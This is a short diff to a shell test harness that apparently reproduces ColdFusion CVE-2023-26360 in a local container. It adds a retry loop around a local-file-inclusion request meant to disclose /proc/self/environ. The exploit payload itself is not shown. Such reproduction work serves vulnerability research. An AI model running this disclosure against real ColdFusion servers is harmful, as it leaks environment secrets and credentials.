@@ -141,8 +141,13 @@ run_baseline() {
   wait_for_coldfusion "$baseline_name" "$baseline_port" "$baseline_dir"
 
   local status
-  status="$(send_metadata_lfi "$baseline_port" "${baseline_dir}/environ.response")"
-  printf 'baseline_lfi_status=%s\n' "$status" >> "${baseline_dir}/attempts.log"
+  # Right after the start ColdFusion sometimes only says that the method is not there.
+  for _ in $(seq 1 10); do
+    status="$(send_metadata_lfi "$baseline_port" "${baseline_dir}/environ.response")"
+    printf 'baseline_lfi_status=%s\n' "$status" >> "${baseline_dir}/attempts.log"
+    if response_contains_environment "${baseline_dir}/environ.response"; then break; fi
+    sleep 2
+  done
   if ! response_contains_environment "${baseline_dir}/environ.response"; then
     cat "${baseline_dir}/environ.response" >&2 || true
     echo "baseline ColdFusion CVE-2023-26360 did not disclose /proc/self/environ" >&2
